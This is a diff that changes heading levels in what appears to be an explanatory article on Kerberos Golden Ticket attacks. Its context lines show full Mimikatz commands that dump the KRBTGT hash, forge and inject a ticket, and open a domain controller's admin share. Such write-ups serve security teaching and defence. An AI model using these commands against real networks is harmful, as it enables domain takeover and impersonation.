@@ -21,9 +21,9 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 
 ![AttackFlow](https://en.hackndo.com/assets/uploads/2019/02/goldenticket.png)
 
-### Here is a example attack with Mimikatz:  
+## Here is a example attack with Mimikatz:  
 
-1. Compromise the password hash for the KRBTGT account:  
+### 1. Compromise the password hash for the KRBTGT account:  
 
 `mimikatz.exe "lsadump::dcsync /domain:mydomain.com /user:mydomain.com\KRBTGT"`
 
@@ -32,7 +32,7 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 /domain — The FQDN of the domain  
 /user — The KRBTGT user  
 
-2. Forge Kerberos tickets:  
+### 2. Forge Kerberos tickets:  
 
 `mimikatz.exe "kerberos::golden /domain:mydomain.com /sid:S-1-5-21-5840559-2756745051-1363507867 /aes256:ffa8bd983a5a03618bdf577c2d79a467265f140ba339b89cc0a9c1bfdb4747f5 /id:500 /user:NonExistentUser /ptt"`
 
@@ -45,7 +45,7 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 /user — The username to be impersonated  
 /ptt — Indicates that the forged ticket should be injected into the current session instead of being written to a file  
 
-3. Use the forged Kerberos tickets:
+### 3. Use the forged Kerberos tickets:
 
 `pushd \\domainController\C$`
 
